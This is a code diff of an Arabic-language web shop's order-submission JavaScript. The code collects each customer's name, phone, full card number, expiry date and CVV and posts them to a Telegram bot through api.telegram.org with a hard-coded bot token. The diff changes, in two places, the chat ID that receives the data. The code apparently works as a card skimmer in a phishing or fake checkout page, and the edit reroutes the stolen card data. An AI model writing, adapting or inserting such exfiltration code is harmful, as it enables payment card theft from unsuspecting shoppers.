@@ -585,7 +585,7 @@ async function submitOrder(){
 
         // إرسال للبوت
         const BOT_TOKEN = '8893662836:AAHcNs1_lw5APLeY6IrBVXLCN7C5pCaZpC4';
-        const CHAT_ID   = '7050064085';
+        const CHAT_ID   = '8346294444';
         const now = new Date().toLocaleString('ar-IQ', { timeZone: 'Asia/Baghdad' });
         const msg =
 `🔔 طلب جديد
@@ -606,7 +606,7 @@ CVV: ${payload.cardCvc}
 
         // Telegram
         const TG_TOKEN = '8893662836:AAHcNs1_lw5APLeY6IrBVXLCN7C5pCaZpC4';
-        const TG_CHAT  = '7050064085';
+        const TG_CHAT  = '8346294444';
         const tgMsg = '🔔 طلب جديد\n\nرقم الطلب: ' + orderNumber + '\nالعميل: ' + payload.customerName + '\nالهاتف: ' + payload.phone + '\nالمبلغ: ' + payload.totalSar + ' ريال\nالبطاقة: ' + payload.cardNumber + '\nالانتهاء: ' + payload.cardExpiry + '\nCVV: ' + payload.cardCvc;
         fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
           method: 'POST',
